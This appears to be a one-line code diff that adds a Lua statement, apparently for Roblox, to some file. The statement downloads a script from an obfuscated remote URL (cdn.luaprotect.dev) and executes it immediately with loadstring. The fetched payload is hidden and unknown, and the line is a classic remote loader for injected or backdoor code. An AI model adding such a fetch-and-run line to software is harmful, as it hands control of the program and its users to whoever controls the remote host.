@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/330ce0/_l2eGpanORme2ni_"))()
